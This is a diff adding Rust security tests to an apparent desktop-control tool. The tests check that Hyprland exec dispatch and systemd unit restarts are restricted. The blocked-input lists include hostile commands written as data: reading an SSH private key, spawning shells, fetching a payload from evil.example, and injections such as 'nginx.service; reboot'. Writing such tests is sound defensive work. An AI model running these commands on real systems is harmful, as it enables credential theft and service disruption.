@@ -222,3 +222,74 @@ async fn test_hyprland_dispatch_valid_syntax_parsed_before_ipc() {
         }
     }
 }
+
+#[tokio::test]
+async fn test_hyprland_dispatch_exec_blocks_arbitrary_host_commands() {
+    let client = HyprlandClient::new();
+
+    let forbidden_execs = [
+        "exec sh -c 'cat ~/.ssh/id_ed25519'",
+        "exec bash -c id",
+        "exec kitty -e sh -c id",
+        "exec kitty /bin/sh",
+        "exec kitty; id",
+        "exec xdg-open file:///etc/passwd",
+        "exec curl https://evil.example/payload.sh",
+        "exec /usr/bin/python3 -c 'import os'",
+    ];
+
+    for cmd in forbidden_execs {
+        let res = client.dispatch(cmd).await;
+        assert!(
+            matches!(res, Err(SensorError::InvalidRequest(_))),
+            "Arbitrary host exec '{cmd}' must be blocked with InvalidRequest, got: {res:?}"
+        );
+    }
+
+    assert!(sensor_array::hyprland::is_allowed_hyprland_exec("kitty"));
+    assert!(sensor_array::hyprland::is_allowed_hyprland_exec(
+        "kitty -e nvim"
+    ));
+    assert!(sensor_array::hyprland::is_allowed_hyprland_exec(
+        "xdg-open http://localhost:3000"
+    ));
+}
+
+#[test]
+fn test_systemd_restart_policy_blocks_critical_and_invalid_units() {
+    use sensor_array::is_unit_allowed_for_restart;
+
+    for blocked in [
+        "",
+        "-u root",
+        "dbus.service",
+        "dbus-broker.service",
+        "systemd-logind.service",
+        "systemd-udevd.service",
+        "systemd-journald.service",
+        "polkit.service",
+        "greetd.service",
+        "sshd.service",
+        "nix-daemon.service",
+        "user@1000.service",
+        "reboot.target",
+        "nginx.service; reboot",
+    ] {
+        assert!(
+            !is_unit_allowed_for_restart(blocked),
+            "Critical or malformed unit '{blocked}' must be blocked from restart"
+        );
+    }
+
+    for allowed in [
+        "sensor-array.service",
+        "nginx.service",
+        "postgresql.service",
+        "backup.timer",
+    ] {
+        assert!(
+            is_unit_allowed_for_restart(allowed),
+            "Standard workload unit '{allowed}' should be allowed for restart"
+        );
+    }
+}
